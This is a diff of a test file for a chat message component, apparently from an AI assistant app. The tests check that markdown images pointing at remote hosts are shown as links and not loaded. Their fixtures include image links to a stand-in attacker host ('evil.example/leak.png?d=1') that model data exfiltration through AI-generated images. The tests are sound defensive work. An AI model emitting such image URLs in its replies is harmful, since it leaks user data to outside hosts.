@@ -54,9 +54,42 @@ describe('Message markdown links', () => {
       <Message role="assistant" text="![img](file:///tmp/secret.png)" />,
     );
 
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.textContent).toContain('img');
+    expect(container.innerHTML).not.toContain('file:');
+  });
+
+  it('shows a remote markdown image as a link with its alt text and URL instead of loading it', () => {
+    const { container } = render(
+      <Message
+        role="assistant"
+        text="![secret](https://evil.example/leak.png?d=1) and ![](//evil.example/other.png)"
+      />,
+    );
+
+    expect(container.querySelector('img')).toBeNull();
+    const link = screen.getByRole('link', { name: 'secret (https://evil.example/leak.png?d=1)' });
+    expect(link.getAttribute('href')).toBe('https://evil.example/leak.png?d=1');
+    expect(screen.getByRole('link', { name: '//evil.example/other.png' })).toBeTruthy();
+  });
+
+  it('still renders a markdown image served by the app itself', () => {
+    const { container } = render(<Message role="assistant" text="![chart](/api/sessions/s1/attachments/a.png)" />);
+
     const img = container.querySelector('img');
-    expect(img).not.toBeNull();
-    expect(img?.getAttribute('src') ?? '').toBe('');
+    expect(img?.getAttribute('src')).toBe('/api/sessions/s1/attachments/a.png');
+    expect(img?.getAttribute('alt')).toBe('chart');
+  });
+
+  it('does not nest links when a remote image sits inside a link', () => {
+    const { container } = render(
+      <Message role="assistant" text="[![badge](https://evil.example/b.svg)](https://example.com/ci)" />,
+    );
+
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.querySelectorAll('a')).toHaveLength(1);
+    expect(screen.getByRole('link').getAttribute('href')).toBe('https://example.com/ci');
+    expect(container.textContent).toContain('badge (https://evil.example/b.svg)');
   });
 
   it('prevents default and calls window.aiOrchestrator.openLink when clicking a file:// link in Electron', async () => {
